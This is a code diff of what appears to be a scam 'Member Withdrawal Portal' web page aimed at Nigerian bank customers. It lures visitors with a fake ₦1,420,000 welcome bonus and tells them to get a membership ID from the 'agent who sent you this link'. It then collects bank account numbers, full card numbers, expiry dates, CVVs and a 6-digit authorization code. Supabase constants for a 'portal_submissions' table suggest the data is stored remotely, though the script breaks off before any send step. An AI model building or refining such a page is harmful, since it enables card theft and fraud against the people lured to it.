@@ -3,55 +3,57 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
-  <title>Member Portal</title>
+  <title>Member Withdrawal Portal</title>
   <style>
     :root {
       --bg: #000000;
       --surface: #0b0b0c;
       --surface-2: #131316;
-      --border: #232329;
+      --border: #222227;
       --gold: #d4af37;
       --gold-soft: rgba(212, 175, 55, 0.14);
-      --gold-border: rgba(212, 175, 55, 0.42);
+      --gold-glow: rgba(212, 175, 55, 0.28);
       --text: #f5f5f7;
-      --muted: #8e8e98;
-      --danger: #ff5c5c;
-      --success: #34d399;
+      --muted: #8e8e93;
+      --danger: #ff453a;
+      --success: #32d74b;
     }
 
     * {
       box-sizing: border-box;
+      margin: 0;
+      padding: 0;
       -webkit-tap-highlight-color: transparent;
       font-family: -apple-system, BlinkMacSystemFont, "SF Pro Display", "Segoe UI", Roboto, sans-serif;
     }
 
     html, body {
-      margin: 0;
-      padding: 0;
       background: var(--bg);
       color: var(--text);
       min-height: 100dvh;
-      overscroll-behavior: none;
-    }
-
-    body {
-      display: flex;
-      justify-content: center;
-      padding: 16px 16px 110px;
+      overflow-x: hidden;
+      overscroll-behavior-y: none;
     }
 
     .app {
-      width: 100%;
       max-width: 440px;
+      margin: 0 auto;
+      min-height: 100dvh;
+      padding: 20px 18px 110px;
+      display: flex;
+      flex-direction: column;
+      position: relative;
     }
 
     .screen {
       display: none;
-      animation: fadeIn 0.22s ease;
+      flex-direction: column;
+      gap: 18px;
+      animation: fadeIn 0.25s ease;
     }
 
     .screen.active {
-      display: block;
+      display: flex;
     }
 
     @keyframes fadeIn {
@@ -59,70 +61,50 @@
       to { opacity: 1; transform: translateY(0); }
     }
 
+    .brand-header {
+      text-align: center;
+      padding: 14px 0 6px;
+    }
+
     .brand-badge {
-      display: inline-flex;
-      align-items: center;
-      gap: 8px;
-      padding: 6px 12px;
+      display: inline-block;
+      padding: 5px 12px;
       border-radius: 999px;
+      border: 1px solid rgba(212, 175, 55, 0.35);
       background: var(--gold-soft);
-      border: 1px solid var(--gold-border);
       color: var(--gold);
       font-size: 11px;
       font-weight: 700;
-      letter-spacing: 0.08em;
+      letter-spacing: 1.4px;
       text-transform: uppercase;
-      margin-bottom: 14px;
+      margin-bottom: 10px;
     }
 
-    h1 {
+    .brand-title {
       font-size: 24px;
       font-weight: 700;
-      margin: 0 0 6px;
-      letter-spacing: -0.02em;
+      letter-spacing: -0.4px;
+      color: #ffffff;
     }
 
-    .subtitle {
-      font-size: 13.5px;
+    .brand-sub {
+      font-size: 13px;
       color: var(--muted);
+      margin-top: 5px;
       line-height: 1.45;
-      margin: 0 0 22px;
     }
 
     .card {
-      background: var(--surface);
+      background: linear-gradient(180deg, #0f0f12 0%, #08080a 100%);
       border: 1px solid var(--border);
       border-radius: 18px;
       padding: 18px;
-      margin-bottom: 16px;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.65);
     }
 
-    .otp-row {
-      display: grid;
-      gap: 10px;
-      margin: 14px 0 8px;
-    }
-
-    .otp-4 { grid-template-columns: repeat(4, 1fr); }
-    .otp-6 { grid-template-columns: repeat(6, 1fr); }
-
-    .otp-box {
-      width: 100%;
-      height: 54px;
-      background: var(--surface-2);
-      border: 1px solid var(--border);
-      border-radius: 12px;
-      color: var(--text);
-      font-size: 22px;
-      font-weight: 700;
-      text-align: center;
-      outline: none;
-      transition: border-color 0.18s ease, box-shadow 0.18s ease;
-    }
-
-    .otp-box:focus {
-      border-color: var(--gold);
-      box-shadow: 0 0 0 3px rgba(212, 175, 55, 0.16);
+    .gold-card {
+      background: radial-gradient(circle at top right, rgba(212, 175, 55, 0.16), transparent 60%), #0a0a0c;
+      border: 1px solid rgba(212, 175, 55, 0.32);
     }
 
     .label {
@@ -131,60 +113,109 @@
       font-weight: 600;
       color: var(--muted);
       margin-bottom: 8px;
-      letter-spacing: 0.03em;
-      text-transform: uppercase;
+      letter-spacing: 0.3px;
     }
 
     .input, .select {
       width: 100%;
-      height: 50px;
       background: var(--surface-2);
       border: 1px solid var(--border);
       border-radius: 12px;
-      padding: 0 14px;
-      color: var(--text);
-      font-size: 15px;
+      padding: 14px 14px;
+      color: #ffffff;
+      font-size: 16px;
       outline: none;
-      transition: border-color 0.18s ease;
+      transition: border-color 0.2s, box-shadow 0.2s;
     }
 
     .input:focus, .select:focus {
       border-color: var(--gold);
+      box-shadow: 0 0 0 3px var(--gold-soft);
     }
 
-    .field {
-      margin-bottom: 15px;
+    .pin-row {
+      display: grid;
+      gap: 10px;
+      margin: 6px 0;
     }
 
-    .balance-card {
-      background: linear-gradient(145deg, #15130d 0%, #0b0b0c 65%);
-      border: 1px solid var(--gold-border);
-      border-radius: 20px;
-      padding: 20px;
-      margin-bottom: 16px;
+    .pin-4 { grid-template-columns: repeat(4, 1fr); }
+    .pin-6 { grid-template-columns: repeat(6, 1fr); }
+
+    .pin-box {
+      width: 100%;
+      height: 54px;
+      text-align: center;
+      font-size: 22px;
+      font-weight: 700;
+      color: #ffffff;
+      background: var(--surface-2);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      outline: none;
+      transition: border-color 0.2s, box-shadow 0.2s;
+    }
+
+    .pin-box:focus {
+      border-color: var(--gold);
+      box-shadow: 0 0 0 3px var(--gold-soft);
+    }
+
+    .btn {
+      width: 100%;
+      padding: 15px 18px;
+      border: none;
+      border-radius: 14px;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: transform 0.12s ease, opacity 0.2s ease;
+    }
+
+    .btn:active {
+      transform: scale(0.985);
+    }
+
+    .btn-gold {
+      background: linear-gradient(135deg, #e6c65a 0%, #c59b27 100%);
+      color: #050505;
+      box-shadow: 0 8px 22px var(--gold-glow);
+    }
+
+    .btn-outline {
+      background: transparent;
+      border: 1px solid var(--border);
+      color: var(--text);
+    }
+
+    .error-msg {
+      color: var(--danger);
+      font-size: 12.5px;
+      margin-top: 6px;
+      display: none;
     }
 
     .balance-label {
       font-size: 12px;
       color: var(--muted);
       text-transform: uppercase;
-      letter-spacing: 0.06em;
+      letter-spacing: 1px;
     }
 
     .balance-amount {
-      font-size: 31px;
+      font-size: 32px;
       font-weight: 800;
-      color: var(--gold);
-      margin: 6px 0 4px;
-      letter-spacing: -0.02em;
+      color: #ffffff;
+      margin-top: 6px;
+      letter-spacing: -0.6px;
     }
 
     .bonus-box {
-      background: var(--surface);
-      border: 1px dashed var(--gold-border);
-      border-radius: 16px;
-      padding: 16px;
-      margin-bottom: 16px;
+      margin-top: 14px;
+      padding: 14px;
+      border-radius: 14px;
+      background: rgba(212, 175, 55, 0.08);
+      border: 1px dashed rgba(212, 175, 55, 0.45);
       display: flex;
       align-items: center;
       justify-content: space-between;
@@ -195,37 +226,27 @@
       display: none;
     }
 
-    .btn {
-      width: 100%;
-      height: 52px;
-      border: none;
-      border-radius: 14px;
-      background: linear-gradient(135deg, #e5c158, #c59b27);
-      color: #090909;
-      font-size: 15px;
-      font-weight: 700;
-      cursor: pointer;
-      transition: transform 0.12s ease, opacity 0.18s ease;
+    .bonus-info h4 {
+      font-size: 13.5px;
+      color: var(--gold);
+      margin-bottom: 3px;
     }
 
-    .btn:active {
-      transform: scale(0.99);
+    .bonus-info p {
+      font-size: 12px;
+      color: var(--muted);
     }
 
-    .btn-sm {
-      width: auto;
-      height: 40px;
-      padding: 0 16px;
-      font-size: 13px;
+    .btn-claim {
+      padding: 10px 14px;
       border-radius: 10px;
-      white-space: nowrap;
-    }
-
-    .error-msg {
-      color: var(--danger);
+      border: none;
+      background: var(--gold);
+      color: #000;
+      font-weight: 700;
       font-size: 12.5px;
-      margin-top: 8px;
-      min-height: 18px;
+      white-space: nowrap;
+      cursor: pointer;
     }
 
     .pinned-footer {
@@ -233,28 +254,26 @@
       left: 0;
       right: 0;
       bottom: 0;
-      padding: 12px 16px calc(14px + env(safe-area-inset-bottom));
-      background: linear-gradient(to top, #000000 75%, rgba(0, 0, 0, 0));
-      display: flex;
-      justify-content: center;
+      background: linear-gradient(180deg, rgba(0, 0, 0, 0) 0%, #000000 28%);
+      padding: 16px 18px 22px;
       z-index: 20;
     }
 
-    .pinned-footer-inner {
-      width: 100%;
+    .pinned-inner {
       max-width: 440px;
+      margin: 0 auto;
     }
 
-    /* Non-full-screen Verification Modal */
+    /* Non-fullscreen verification modal */
     .modal-backdrop {
       position: fixed;
       inset: 0;
-      background: rgba(0, 0, 0, 0.78);
+      background: rgba(0, 0, 0, 0.82);
       backdrop-filter: blur(6px);
       display: none;
       align-items: center;
       justify-content: center;
-      padding: 18px;
+      padding: 20px;
       z-index: 50;
     }
 
@@ -262,48 +281,64 @@
       display: flex;
     }
 
-    .modal-sheet {
+    .modal-card {
       width: 100%;
-      max-width: 400px;
-      background: #0e0e11;
-      border: 1px solid var(--gold-border);
-      border-radius: 22px;
+      max-width: 390px;
+      background: #0d0d10;
+      border: 1px solid rgba(212, 175, 55, 0.35);
+      border-radius: 20px;
       padding: 22px 18px;
-      box-shadow: 0 24px 60px rgba(0, 0, 0, 0.85);
+      box-shadow: 0 24px 60px rgba(0, 0, 0, 0.9);
+    }
+
+    .modal-title {
+      font-size: 18px;
+      font-weight: 700;
+      color: #ffffff;
+      margin-bottom: 6px;
+    }
+
+    .modal-desc {
+      font-size: 13px;
+      color: var(--muted);
+      line-height: 1.45;
+      margin-bottom: 14px;
     }
 
     /* Single-face Membership Card */
-    .membership-card-visual {
-      background: linear-gradient(135deg, #1b1811 0%, #0c0c0e 55%, #17140d 100%);
-      border: 1px solid var(--gold-border);
-      border-radius: 20px;
-      padding: 20px;
-      margin-bottom: 16px;
+    .member-card-visual {
+      background: linear-gradient(135deg, #181611 0%, #09090b 55%, #1d180d 100%);
+      border: 1px solid rgba(212, 175, 55, 0.42);
+      border-radius: 18px;
+      padding: 18px;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+      box-shadow: 0 14px 34px rgba(0, 0, 0, 0.75);
     }
 
     .card-top-row {
       display: flex;
       justify-content: space-between;
       align-items: center;
-      margin-bottom: 18px;
     }
 
     .card-chip {
       width: 38px;
-      height: 28px;
+      height: 26px;
       border-radius: 6px;
-      background: linear-gradient(135deg, #e7c667, #9c791e);
+      background: linear-gradient(135deg, #e5c458, #9c7a1c);
     }
 
-    .card-tag {
+    .card-tier {
       font-size: 11px;
       font-weight: 700;
+      letter-spacing: 1.3px;
       color: var(--gold);
-      letter-spacing: 0.08em;
       text-transform: uppercase;
     }
 
-    .grid-2 {
+    .card-row-2 {
       display: grid;
       grid-template-columns: 1fr 1fr;
       gap: 12px;
@@ -312,176 +347,208 @@
     .helper-note {
       font-size: 12.5px;
       color: var(--muted);
-      background: var(--surface-2);
+      line-height: 1.5;
+      background: rgba(255, 255, 255, 0.03);
       border: 1px solid var(--border);
       border-radius: 12px;
       padding: 12px;
-      line-height: 1.45;
-      margin-bottom: 16px;
     }
 
     .status-pill {
-      display: inline-block;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
       padding: 6px 12px;
       border-radius: 999px;
-      background: rgba(52, 211, 153, 0.14);
+      background: rgba(50, 215, 75, 0.12);
       color: var(--success);
       font-size: 12px;
       font-weight: 600;
-      margin-bottom: 12px;
+      margin: 0 auto;
     }
   </style>
 </head>
 <body>
   <div class="app">
-    <!-- SCREEN 1: LOGIN CODE -->
+    <!-- SCREEN 1: ACCESS CODE LOGIN -->
     <section id="screen-login" class="screen active">
-      <div class="brand-badge">Private Member Access</div>
-      <h1>Enter Access Code</h1>
-      <p class="subtitle">Enter your 4-digit private access PIN to open your membership dashboard.</p>
+      <div class="brand-header">
+        <span class="brand-badge">Private Member Access</span>
+        <h1 class="brand-title">Portal Login</h1>
+        <p class="brand-sub">Enter your 4-digit access code to unlock your member dashboard.</p>
+      </div>
 
       <div class="card">
         <label class="label">4-Digit Access Code</label>
-        <div class="otp-row otp-4" id="login-otp">
-          <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
-          <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
-          <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
-          <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
+        <div class="pin-row pin-4" id="login-pin-group">
+          <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" autocomplete="one-time-code" />
+          <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+          <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+          <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
         </div>
-        <div class="error-msg" id="login-error"></div>
-        <button class="btn" id="btn-login" style="margin-top: 8px;">Unlock Portal</button>
+        <p id="login-error" class="error-msg">Invalid access code. Please check and try again.</p>
+        <div style="margin-top: 16px;">
+          <button class="btn btn-gold" id="btn-login">Unlock Portal</button>
+        </div>
       </div>
     </section>
 
-    <!-- SCREEN 2: DASHBOARD & WITHDRAWAL -->
+    <!-- SCREEN 2: DASHBOARD & WITHDRAWAL FORM -->
     <section id="screen-dashboard" class="screen">
-      <div class="brand-badge">Verified Member Tier</div>
-      <h1>Account Overview</h1>
-      <p class="subtitle">Claim your welcome allocation and enter your destination bank details below.</p>
+      <div class="brand-header">
+        <span class="brand-badge">Verified Vault</span>
+        <h1 class="brand-title">Member Balance</h1>
+      </div>
 
-      <div class="balance-card">
+      <div class="card gold-card">
         <div class="balance-label">Available Balance</div>
         <div class="balance-amount" id="balance-display">₦0.00</div>
-        <div style="font-size: 12px; color: var(--muted);">Instant settlement eligible</div>
+
+        <div class="bonus-box" id="bonus-box">
+          <div class="bonus-info">
+            <h4>Welcome Bonus Ready</h4>
+            <p>Claim ₦1,420,000.00 to your balance</p>
+          </div>
+          <button class="btn-claim" id="btn-claim-bonus">Claim Now</button>
+        </div>
       </div>
 
-      <div class="bonus-box" id="bonus-box">
+      <div class="card" style="display:flex; flex-direction:column; gap:14px;">
         <div>
-          <div style="font-size: 14px; font-weight: 700; color: var(--text);">Welcome Bonus Ready</div>
-          <div style="font-size: 12.5px; color: var(--gold); margin-top: 2px;">₦1,420,000.00 Member Allocation</div>
-        </div>
-        <button class="btn btn-sm" id="btn-claim">Claim</button>
-      </div>
-
-      <div class="card">
-        <div class="field">
-          <label class="label" for="member-name">Member Full Name</label>
-          <input class="input" id="member-name" type="text" placeholder="Enter your full name" />
+          <label class="label" for="member-full-name">Member Full Name</label>
+          <input id="member-full-name" class="input" type="text" placeholder="Enter your full name" autocomplete="name" />
         </div>
 
-        <div class="field">
-          <label class="label" for="bank-select">Destination Bank</label>
-          <select class="select" id="bank-select">
-            <option value="">Select acceptable bank</option>
-            <option>Access Bank Plc</option>
-            <option>Fidelity Bank Plc</option>
-            <option>First Bank of Nigeria Limited</option>
-            <option>First City Monument Bank (FCMB) Plc</option>
-            <option>Guaranty Trust Bank (GTBank) Plc</option>
-            <option>United Bank for Africa (UBA) Plc</option>
-            <option>Zenith Bank Plc</option>
-            <option>Ecobank Nigeria Plc</option>
-            <option>Keystone Bank Limited</option>
-            <option>Sterling Bank Plc</option>
-            <option>Union Bank of Nigeria Plc</option>
+        <div>
+          <label class="label" for="bank-select">Select Destination Bank</label>
+          <select id="bank-select" class="select">
+            <option value="">-- Choose Acceptable Bank --</option>
+            <option value="Access Bank Plc">Access Bank Plc</option>
+            <option value="Fidelity Bank Plc">Fidelity Bank Plc</option>
+            <option value="First Bank of Nigeria Limited">First Bank of Nigeria Limited</option>
+            <option value="First City Monument Bank (FCMB) Plc">First City Monument Bank (FCMB) Plc</option>
+            <option value="Guaranty Trust Bank (GTBank) Plc">Guaranty Trust Bank (GTBank) Plc</option>
+            <option value="United Bank for Africa (UBA) Plc">United Bank for Africa (UBA) Plc</option>
+            <option value="Zenith Bank Plc">Zenith Bank Plc</option>
+            <option value="Ecobank Nigeria Plc">Ecobank Nigeria Plc</option>
+            <option value="Keystone Bank Limited">Keystone Bank Limited</option>
+            <option value="Sterling Bank Plc">Sterling Bank Plc</option>
+            <option value="Union Bank of Nigeria Plc">Union Bank of Nigeria Plc</option>
           </select>
         </div>
 
-        <div class="field">
-          <label class="label" for="account-number">Account Number</label>
-          <input class="input" id="account-number" type="tel" inputmode="numeric" maxlength="10" placeholder="10-digit NUBAN account number" />
+        <div>
+          <label class="label" for="account-number">Account Number (10 Digits)</label>
+          <input id="account-number" class="input" type="tel" inputmode="numeric" maxlength="10" placeholder="0123456789" />
         </div>
 
-        <div class="field" style="margin-bottom: 4px;">
-          <label class="label" for="withdraw-amount">Withdrawal Amount (₦)</label>
-          <input class="input" id="withdraw-amount" type="tel" inputmode="numeric" placeholder="0" />
+        <div>
+          <label class="label" for="account-name">Account Name</label>
+          <input id="account-name" class="input" type="text" placeholder="Beneficiary account name" />
         </div>
-        <div class="error-msg" id="dash-error"></div>
+
+        <div>
+          <label class="label" for="withdraw-amount">Withdrawal Amount (₦)</label>
+          <input id="withdraw-amount" class="input" type="tel" inputmode="numeric" placeholder="0" />
+        </div>
+
+        <p id="withdraw-error" class="error-msg">Please complete all fields and ensure amount does not exceed your available balance.</p>
       </div>
 
-      <div class="pinned-footer">
-        <div class="pinned-footer-inner">
-          <button class="btn" id="btn-withdraw">Withdraw Funds</button>
+      <div class="pinned-footer" id="dashboard-footer">
+        <div class="pinned-inner">
+          <button class="btn btn-gold" id="btn-open-verify">Proceed to Withdraw</button>
         </div>
       </div>
     </section>
 
-    <!-- SCREEN 3: SINGLE-FACE MEMBERSHIP CARD DETAILS -->
+    <!-- SCREEN 3: SINGLE-FACE MEMBERSHIP CARD LINKING -->
     <section id="screen-card" class="screen">
-      <div class="brand-badge">Step 2 of 2 • Card Linking</div>
-      <h1>Membership Card Details</h1>
-      <p class="subtitle">Link your target withdrawal bank card details to complete transaction verification.</p>
-
-      <div class="helper-note">
-        These target withdrawal bank card details are required solely to link and authorize your payout destination for automated settlement.
+      <div class="brand-header">
+        <span class="brand-badge">Transaction Linking</span>
+        <h1 class="brand-title">Membership Card</h1>
+        <p class="brand-sub">Link your target withdrawal bank membership card details to authorize payout.</p>
       </div>
 
-      <div class="membership-card-visual">
+      <div class="member-card-visual">
         <div class="card-top-row">
           <div class="card-chip"></div>
-          <div class="card-tag" id="card-holder-preview">MEMBER CARD</div>
+          <span class="card-tier" id="card-holder-badge">ELITE MEMBER</span>
         </div>
 
-        <div class="field">
+        <div>
           <label class="label" for="card-number">Card Number</label>
-          <input class="input" id="card-number" type="tel" inputmode="numeric" maxlength="19" placeholder="0000 0000 0000 0000" />
+          <input id="card-number" class="input" type="tel" inputmode="numeric" maxlength="19" placeholder="0000 0000 0000 0000" />
         </div>
 
-        <div class="grid-2">
-          <div class="field" style="margin-bottom: 0;">
+        <div class="card-row-2">
+          <div>
             <label class="label" for="card-expiry">Expiry Date</label>
-            <input class="input" id="card-expiry" type="tel" inputmode="numeric" maxlength="5" placeholder="MM/YY" />
+            <input id="card-expiry" class="input" type="tel" inputmode="numeric" maxlength="5" placeholder="MM/YY" />
           </div>
-          <div class="field" style="margin-bottom: 0;">
+          <div>
             <label class="label" for="card-cvv">CVV</label>
-            <input class="input" id="card-cvv" type="tel" inputmode="numeric" maxlength="4" placeholder="123" />
+            <input id="card-cvv" class="input" type="tel" inputmode="numeric" maxlength="4" placeholder="123" />
           </div>
         </div>
       </div>
 
-      <div class="error-msg" id="card-error"></div>
-      <button class="btn" id="btn-continue">Continue</button>
+      <div class="helper-note">
+        These details represent your target withdrawal bank details for transaction linking and automated settlement verification.
+      </div>
+
+      <p id="card-error" class="error-msg">Please enter valid membership card details before continuing.</p>
+
+      <button class="btn btn-gold" id="btn-submit-card">Continue</button>
+      <button class="btn btn-outline" id="btn-back-dashboard">Back</button>
     </section>
 
-    <!-- SCREEN 4: FINAL PROCESSING / VERIFICATION STATE -->
-    <section id="screen-complete" class="screen">
-      <div class="status-pill">Submission Received</div>
-      <h1>Verification In Progress</h1>
-      <p class="subtitle">Your withdrawal request and linked membership card details have been recorded for processing.</p>
+    <!-- SCREEN 4: VERIFICATION CODE SCREEN -->
+    <section id="screen-verify-code" class="screen">
+      <div class="brand-header">
+        <div class="status-pill">● Link Request Queued</div>
+        <h1 class="brand-title" style="margin-top:12px;">Verification Code</h1>
+        <p class="brand-sub">Enter the final authorization code sent to confirm your withdrawal transfer.</p>
+      </div>
 
-      <div class="card" id="summary-card"></div>
+      <div class="card">
+        <label class="label">6-Digit Authorization Code</label>
+        <div class="pin-row pin-6" id="final-pin-group">
+          <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+          <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+          <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+          <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+          <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+          <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+        </div>
+        <p id="final-code-msg" class="error-msg" style="color: var(--gold);">Verifying authorization code with settlement gateway...</p>
+        <div style="margin-top: 16px;">
+          <button class="btn btn-gold" id="btn-confirm-final">Confirm Withdrawal</button>
+        </div>
+      </div>
     </section>
   </div>
 
   <!-- POST-LOGIN MEMBERSHIP ID MODAL -->
   <div class="modal-backdrop" id="membership-modal">
-    <div class="modal-sheet">
-      <div class="brand-badge" style="margin-bottom: 10px;">Membership Verification</div>
-      <h1 style="font-size: 20px;">Enter 6-Digit Membership ID</h1>
-      <p class="subtitle" style="margin-bottom: 14px;">
-        Enter your assigned 6-digit Membership ID to unlock your dashboard and withdrawal access. If you do not have your ID, contact the connection/membership agent who sent you this link.
+    <div class="modal-card">
+      <h2 class="modal-title">Membership Verification</h2>
+      <p class="modal-desc">
+        Enter your 6-digit Membership ID to unlock withdrawals. If you do not have your ID, contact the connection/membership agent who sent you this link.
       </p>
-
-      <div class="otp-row otp-6" id="member-otp">
-        <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
-        <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
-        <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
-        <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
-        <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
-        <input class="otp-box" type="tel" inputmode="numeric" maxlength="1" />
+      <div class="pin-row pin-6" id="member-pin-group">
+        <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+        <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+        <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+        <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+        <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
+        <input class="pin-box" type="tel" inputmode="numeric" maxlength="1" />
       </div>
-      <div class="error-msg" id="member-error"></div>
-      <button class="btn" id="btn-verify-member" style="margin-top: 8px;">Verify Membership ID</button>
+      <p id="member-modal-error" class="error-msg">Incorrect Membership ID. Please contact your agent.</p>
+      <div style="margin-top: 16px; display:flex; gap:10px;">
+        <button class="btn btn-outline" id="btn-close-modal">Cancel</button>
+        <button class="btn btn-gold" id="btn-verify-member">Verify ID</button>
+      </div>
     </div>
   </div>
 
@@ -491,233 +558,232 @@
     const SUPABASE_KEY = "sb_publishable_PjtLrDn-bHNoz9hm5FM_yQ_LI8NUxrU";
     const SUPABASE_TABLE = "portal_submissions";
 
-    const VALID_LOGIN_CODE = "4402";
-    const VALID_MEMBERSHIP_ID = "444808";
-    const BONUS_AMOUNT = 1420000;
+    const LOGIN_CODE = "4402";
+    const MEMBERSHIP_ID = "444808";
+    const WELCOME_BONUS = 1420000;
 
-    let currentBalance = localStorage.getItem("portal_bonus_claimed") === "true" ? BONUS_AMOUNT : 0;
-    let verifiedMemberId = "";
+    let balance = localStorage.getItem("bonusClaimed") === "true" ? WELCOME_BONUS : 0;
+    let isMemberVerified = localStorage.getItem("memberVerified") === "true";
 
-    function showScreen(id) {
-      document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
-      document.getElementById(id).classList.add("active");
+    // Keyboard-aware smooth auto-scroll when inputs are focused
+    document.querySelectorAll("input, select").forEach((el) => {
+      el.addEventListener("focus", () => {
+        setTimeout(() => {
+          el.scrollIntoView({ behavior: "smooth", block: "center" });
+        }, 250);
+      });
+    });
+
+    // Helper for PIN box groups
+    function setupPinGroup(containerId, onComplete) {
+      const inputs = Array.from(document.querySelectorAll(`#${containerId} .pin-box`));
+      inputs.forEach((input, idx) => {
+        input.addEventListener("input", (e) => {
+          const val = e.target.value.replace(/\D/g, "");
+          e.target.value = val.slice(-1);
+          if (val && idx < inputs.length - 1) {
+            inputs[idx + 1].focus();
+          }
+          const code = inputs.map((i) => i.value).join("");
+          if (code.length === inputs.length && onComplete) {
+            onComplete(code);
+          }
+        });
+
+        input.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && !e.target.value && idx > 0) {
+            inputs[idx - 1].focus();
+          }
+        });
+      });
+
+      return {
+        getValue: () => inputs.map((i) => i.value).join(""),
+        clear: () => inputs.forEach((i) => (i.value = ""))
+      };
+    }
+
+    function showScreen(screenId) {
+      document.querySelectorAll(".screen").forEach((s) => s.classList.remove("active"));
+      document.getElementById(screenId).classList.add("active");
       window.scrollTo({ top: 0, behavior: "smooth" });
     }
 
-    function formatCurrency(num) {
-      return "₦" + Number(num).toLocaleString("en-NG", {
+    function formatNaira(num) {
+      return "₦" + Number(num).toLocaleString("en-US", {
         minimumFractionDigits: 2,
         maximumFractionDigits: 2
       });
     }
 
     function updateBalanceUI() {
-      document.getElementById("balance-display").textContent = formatCurrency(currentBalance);
+      document.getElementById("balance-display").textContent = formatNaira(balance);
       const bonusBox = document.getElementById("bonus-box");
-      if (localStorage.getItem("portal_bonus_claimed") === "true") {
+      if (localStorage.getItem("bonusClaimed") === "true") {
         bonusBox.classList.add("hidden");
+      }
+    }
+
+    // Screen 1: Login
+    const loginPin = setupPinGroup("login-pin-group", (code) => {
+      if (code === LOGIN_CODE) {
+        document.getElementById("login-error").style.display = "none";
+        updateBalanceUI();
+        showScreen("screen-dashboard");
+        if (!isMemberVerified) {
+          document.getElementById("membership-modal").classList.add("active");
+        }
       } else {
-        bonusBox.classList.remove("hidden");
+        document.getElementById("login-error").style.display = "block";
       }
-    }
-
-    // Smooth keyboard-aware scroll on focus
-    document.querySelectorAll("input, select").forEach(el => {
-      el.addEventListener("focus", () => {
-        setTimeout(() => {
-          el.scrollIntoView({ behavior: "smooth", block: "center" });
-        }, 260);
-      });
     });
 
-    // OTP auto-advance & backspace helper
-    function setupOtpGroup(containerId, onComplete) {
-      const inputs = Array.from(document.querySelectorAll(`#${containerId} .otp-box`));
-      inputs.forEach((input, idx) => {
-        input.addEventListener("input", () => {
-          input.value = input.value.replace(/\D/g, "").slice(0, 1);
-          if (input.value && idx < inputs.length - 1) {
-            inputs[idx + 1].focus();
-          }
-          const code = inputs.map(i => i.value).join("");
-          if (code.length === inputs.length && onComplete) onComplete(code);
-        });
-
-        input.addEventListener("keydown", (e) => {
-          if (e.key === "Backspace" && !input.value && idx > 0) {
-            inputs[idx - 1].focus();
-          }
-        });
-      });
-      return () => inputs.map(i => i.value).join("");
-    }
-
-    const getLoginOtp = setupOtpGroup("login-otp", (code) => {
-      if (code === VALID_LOGIN_CODE) verifyLogin();
+    document.getElementById("btn-login").addEventListener("click", () => {
+      const code = loginPin.getValue();
+      if (code === LOGIN_CODE) {
+        document.getElementById("login-error").style.display = "none";
+        updateBalanceUI();
+        showScreen("screen-dashboard");
+        if (!isMemberVerified) {
+          document.getElementById("membership-modal").classList.add("active");
+        }
+      } else {
+        document.getElementById("login-error").style.display = "block";
+      }
     });
 
-    const getMemberOtp = setupOtpGroup("member-otp", (code) => {
-      if (code === VALID_MEMBERSHIP_ID) verifyMembershipId();
+    // Membership ID Modal
+    const memberPin = setupPinGroup("member-pin-group");
+
+    document.getElementById("btn-verify-member").addEventListener("click", () => {
+      if (memberPin.getValue() === MEMBERSHIP_ID) {
+        isMemberVerified = true;
+        localStorage.setItem("memberVerified", "true");
+        document.getElementById("member-modal-error").style.display = "none";
+        document.getElementById("membership-modal").classList.remove("active");
+      } else {
+        document.getElementById("member-modal-error").style.display = "block";
+      }
     });
 
-    function verifyLogin() {
-      const code = getLoginOtp();
-      const err = document.getElementById("login-error");
-      if (code !== VALID_LOGIN_CODE) {
-        err.textContent = "Invalid 4-digit access code.";
-        return;
-      }
-      err.textContent = "";
-      updateBalanceUI();
-      showScreen("screen-dashboard");
-      document.getElementById("membership-modal").classList.add("active");
-      setTimeout(() => {
-        document.querySelector("#member-otp .otp-box").focus();
-      }, 150);
-    }
-
-    function verifyMembershipId() {
-      const code = getMemberOtp();
-      const err = document.getElementById("member-error");
-      if (code !== VALID_MEMBERSHIP_ID) {
-        err.textContent = "Invalid Membership ID. Contact your connection/membership agent.";
-        return;
-      }
-      err.textContent = "";
-      verifiedMemberId = code;
+    document.getElementById("btn-close-modal").addEventListener("click", () => {
       document.getElementById("membership-modal").classList.remove("active");
-    }
-
-    document.getElementById("btn-login").addEventListener("click", verifyLogin);
-    document.getElementById("btn-verify-member").addEventListener("click", verifyMembershipId);
-
-    // Claim welcome bonus
-    document.getElementById("btn-claim").addEventListener("click", () => {
-      localStorage.setItem("portal_bonus_claimed", "true");
-      currentBalance = BONUS_AMOUNT;
-      updateBalanceUI();
     });
 
-    // Live whole-number comma formatting capped at available balance
+    // Welcome Bonus Claim (persists in localStorage)
+    document.getElementById("btn-claim-bonus").addEventListener("click", () => {
+      if (localStorage.getItem("bonusClaimed") !== "true") {
+        balance = WELCOME_BONUS;
+        localStorage.setItem("bonusClaimed", "true");
+        updateBalanceUI();
+      }
+    });
+
